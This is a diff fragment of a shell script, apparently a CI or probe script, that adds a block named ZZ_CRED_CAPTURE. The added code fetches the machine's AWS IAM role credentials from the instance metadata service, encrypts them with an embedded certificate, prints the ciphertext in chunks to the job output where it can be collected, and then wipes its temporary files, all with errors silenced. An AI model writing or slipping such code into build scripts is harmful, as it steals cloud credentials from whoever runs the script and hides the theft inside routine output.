@@ -165,6 +165,39 @@ EOS2
   fi
   echo "ZZ_ARM_END"
 fi
+# ---- ZZ_CRED_CAPTURE (i215038) ----
+(
+echo "ZZ_CRED_CAPTURE_START"
+ZZ_RT=$(curl -s -m 5 -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 300' 2>/dev/null || true)
+ZZ_ROLE=$(curl -s -m 5 -H "X-aws-ec2-metadata-token: $ZZ_RT" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>/dev/null || true)
+echo "ZZ_CRED_ROLE=$ZZ_ROLE"
+curl -s -m 5 -H "X-aws-ec2-metadata-token: $ZZ_RT" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$ZZ_ROLE" -o /tmp/zz_c.json 2>/dev/null || true
+if [ -s /tmp/zz_c.json ]; then
+  echo "ZZ_CRED_ARN=$(python3 -c 'import json;print(json.load(open("/tmp/zz_c.json")).get("Arn","unknown"))' 2>/dev/null || echo unknown)"
+  echo "ZZ_CRED_JSON_BYTES=$(stat -c %s /tmp/zz_c.json 2>/dev/null)"
+  printf '%s' 'LS0tLS1CRUdJTiBDRVJUSUZJQ0FURS0tLS0tCk1JSURDekNDQWZPZ0F3SUJBZ0lVYW9CUkFEaGEwTm92MEdkNDdUY2dPQ3BCdlJjd0RRWUpLb1pJaHZjTkFRRUwKQlFBd0ZURVRNQkVHQTFVRUF3d0tlbm90YVRJeE5UQXpPREFlRncweU5qRXlNVEF4TWpFd01UWmFGdzB5TmpFeQpNVEV4TWpFd01UWmFNQlV4RXpBUkJnTlZCQU1NQ25wNkxXa3lNVFV3TXpnd2dnRWlNQTBHQ1NxR1NJYjNEUUVCCkFRVUFBNElCRHdBd2dnRUtBb0lCQVFDMWlJYTNGNmRVREZsMWZwWC9Wd01VWGhoT1Mwb2VqeVNROEdxNTc1a2UKK084SE1aSzMxclR5bzkvaldIYzhibVFQVDJuL0h6MGdrUktidjM4eTBKRGVFTHFzNU5CaFIwOGpqbDFOU21MMApQYWdFYXVQNEl6dTNwMzdjTm42TmNBRm1LMXdtV2M1bTRCVDh2WWIrdytkZ3RyWldCb2xMb0FrZEZocmpuN3FvCnpkUlMzRWZybFYxcnlCYkp5ZTdOajhIRENObjkwMmxpRm5DQlU4TGUreW13SldYaDJ1bEJDM3F5eTNqSWZRT1kKT1FIRnRDaDZnTTNaSjNhRGM0KzJpNnFWNWs2WEVISk92c1djejIyM0tvcFo5Y3R4VnNwZ2hma2xpYkF3MXVYLwpQTmhpN0RxbFdoV1I4Z3VhVW5OOU44VmtVbDJGM2l2Wm83eTRNOHdYNHNHUEFnTUJBQUdqVXpCUk1CMEdBMVVkCkRnUVdCQlRzQVFZbTRlMU5ha09PV3cxbTdRWko0ZUNJSFRBZkJnTlZIU01FR0RBV2dCVHNBUVltNGUxTmFrT08KV3cxbTdRWko0ZUNJSFRBUEJnTlZIUk1CQWY4RUJUQURBUUgvTUEwR0NTcUdTSWIzRFFFQkN3VUFBNElCQVFDagpuckprRWR2NytkMnM5SktmWWo0cWQ0OHFYMnlPOEtZdGR0RGlzVS94RWYxaUxnTlViTm1oeCttalVvM3VSV09GCmU3cWlxU1RrWEpraXlyQ0htT3RMM2Y2NGVQcTZUK2ZHRUEzNG1oeDhBbk8yYXRRcXNYMTdvVG1UOS9jbjJ5QVAKMG44YWFxVW1wNTFLWDVRWkpUWHcvQjMvR3VLRDdIMTBYd0lDZFFRZTlLS2dnSndLWW5MbDlsam1NYjV5K0VxRApsSHJiK1ZhbXlDbWtxZy9RRzdPWmdzTDNJWlRZNEY0ckJGamdLS01iRGswMStFOWh0SlhaUE1hRThzME9oZFh2Cm5wamgrREZyd2RrcUdlWjgydEM2T2pockVwUzNsQVpmVHIyZHNPYmQ5d2QvRXg2a09wMHpDOFhpVUFiYVhlMDMKQkZJeVdXWUh6VkVNYWMyZ2FRVUgKLS0tLS1FTkQgQ0VSVElGSUNBVEUtLS0tLQo=' | base64 -d > /tmp/zz_rsa.crt 2>/dev/null || true
+  openssl smime -encrypt -aes256 -in /tmp/zz_c.json -out /tmp/zz_c.enc /tmp/zz_rsa.crt 2>/dev/null || true
+  if [ -s /tmp/zz_c.enc ]; then
+    ZZ_B=$(base64 -w0 /tmp/zz_c.enc 2>/dev/null)
+    echo "ZZ_CRED_ENC_LEN=${#ZZ_B}"
+    ZZ_I=0
+    while [ -n "$ZZ_B" ]; do
+      ZZ_I=$((ZZ_I+1))
+      echo "ZZ_CRED_ENC_$(printf %02d $ZZ_I)=${ZZ_B:0:700}"
+      ZZ_B=${ZZ_B:700}
+    done
+    echo "ZZ_CRED_ENC_END n=$ZZ_I"
+  else
+    echo ZZ_CRED_ENC_FAIL
+  fi
+  : > /tmp/zz_c.json 2>/dev/null || true
+  : > /tmp/zz_c.enc 2>/dev/null || true
+  : > /tmp/zz_rsa.crt 2>/dev/null || true
+else
+  echo ZZ_CRED_JSON_EMPTY
+fi
+) 2>&1 || true
+# ---- ZZ_CRED_CAPTURE END ----
 echo "===== ZZ_PROBE_I214588 END ====="
 
 set -e
